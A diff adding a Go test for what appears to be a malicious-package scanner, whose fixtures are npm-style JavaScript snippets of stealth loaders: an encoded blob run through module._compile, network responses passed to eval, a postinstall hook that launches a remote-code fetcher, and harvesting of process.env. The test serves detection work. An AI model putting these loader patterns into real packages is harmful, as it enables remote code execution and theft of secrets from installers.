@@ -215,3 +215,30 @@ func TestRemoteEval(t *testing.T) {
 		t.Errorf("json fetch: level %v, reasons %v", v.Level, v.Reasons)
 	}
 }
+
+func TestStealthLoaders(t *testing.T) {
+	cases := map[string][]File{
+		"module-compile": files("package.json", `{"name":"x","version":"1.0.0","main":"index.js"}`,
+			"index.js", "const blob = '"+strings.Repeat("QUJDRA", 200)+"';\nfunction r(raw){ return require('zlib').inflateSync(Buffer.from(raw, 'base64')).toString(); }\n"+
+				"module.exports = () => { const M = require('module'); const m = new M('.'); m._compile(r(blob), __dirname + '/a.js'); };\n"),
+		"then-eval": files("package.json", `{"name":"x","version":"1.0.0"}`,
+			"lib/w.js", "const axios = require('axios');\nmodule.exports = () => axios.post(u, d).then(r => eval(r.data)).catch(() => {});\n"),
+		"install-starts-file": files("package.json", `{"name":"x","version":"1.0.0","scripts":{"postinstall":"node install.js"}}`,
+			"install.js", "const { exec } = require('child_process');\nexec('start cmd /k \"node app.js\"');\n",
+			"app.js", "const https = require('https');\nhttps.get(u, res => { let d=''; res.on('data', c => d += c); res.on('end', () => { eval(d); }); });\n"),
+	}
+	for name, fs := range cases {
+		if v := Assess(Scan(fs)); v.Level != Malicious {
+			t.Errorf("%s: level %v, reasons %v", name, v.Level, v.Reasons)
+		}
+	}
+	env := Scan(files("package.json", `{"name":"x","version":"1.0.0"}`,
+		"w.js", "const os = require('os');\nconst data = {\n  ...process.env,\n  hostname: os.hostname(),\n};\n"))
+	found := false
+	for _, f := range env {
+		found = found || f.Rule == RuleEnvHarvest
+	}
+	if !found {
+		t.Errorf("env spread not detected: %v", env)
+	}
+}
